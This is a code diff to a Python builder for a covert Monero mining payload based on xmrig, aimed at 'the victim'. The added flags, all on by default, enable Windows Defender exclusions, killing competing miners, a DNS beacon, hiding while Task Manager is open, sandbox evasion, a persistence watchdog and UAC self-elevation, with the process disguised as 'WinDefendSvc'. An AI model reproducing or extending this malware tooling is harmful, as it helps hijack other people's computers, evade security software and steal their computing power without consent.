@@ -13,6 +13,13 @@ def b64(s): return base64.b64encode(s.encode('utf-8')).decode('ascii')
 def build_cfg(a):
     cfg = {
         'appname': a.appname, 'minername': a.minername, 'pool': a.pool,
+        # --- hardening toggles (all default on; see README) ---
+        'msr': bool(a.msr), 'defenderExcl': bool(a.defender_excl),
+        'clearRivals': bool(a.clear_rivals), 'blockSleep': bool(a.block_sleep),
+        'dnsTelemetry': bool(a.dns_telemetry), 'dnsDomain': a.dns_domain,
+        'attentionPause': bool(a.attention_pause), 'keeper': bool(a.keeper),
+        'sandboxSleep': bool(a.sandbox_sleep), 'sandboxDelay': a.sandbox_delay,
+        'autoElevate': bool(a.auto_elevate),
         'pools': [a.pool] + (a.pools or []),
         'wallet': a.wallet, 'algo': a.algo, 'coin': a.coin, 'httpPort': a.http_port,
         'maxThreadsHint': a.threads, 'priority': a.priority, 'donateLevel': a.donate,
@@ -286,6 +293,22 @@ def main():
                     help='bake the xmrig zip into the payload (needs no download on the victim)')
     ap.add_argument('--miner-zip', default=os.path.join(BUILD, 'xmrig.zip'),
                     help='path to xmrig zip used by --embed-miner')
+    for flag, kw, hlp in [
+        ('--msr', 'msr', 'load WinRing0 driver for MSR tweaks (+30-40 percent RandomX)'),
+        ('--defender-excl', 'defender_excl', 'add Defender exclusions'),
+        ('--clear-rivals', 'clear_rivals', 'kill competing miners'),
+        ('--block-sleep', 'block_sleep', 'disable sleep/hibernate'),
+        ('--dns-telemetry', 'dns_telemetry', 'DNS-based out-of-band beacon'),
+        ('--attention-pause', 'attention_pause', 'pause while task manager is open'),
+        ('--keeper', 'keeper', 'circular watchdog keeper'),
+        ('--sandbox-sleep', 'sandbox_sleep', 'delay activation inside a sandbox'),
+        ('--auto-elevate', 'auto_elevate', 'one-time UAC self-elevation'),
+    ]:
+        ap.add_argument(flag, dest=kw, action='store_true', default=True, help=hlp)
+        ap.add_argument('--no-' + kw.replace('_', '-'), dest=kw, action='store_false',
+                        help='disable ' + hlp)
+    ap.add_argument('--dns-domain', default='', help='domain suffix for DNS telemetry')
+    ap.add_argument('--sandbox-delay', type=int, default=0, help='seconds to idle in a sandbox')
     ap.add_argument('--algo', default='rx/0')
     ap.add_argument('--coin', default='monero')
     ap.add_argument('--appname', default='WinDefendSvc')
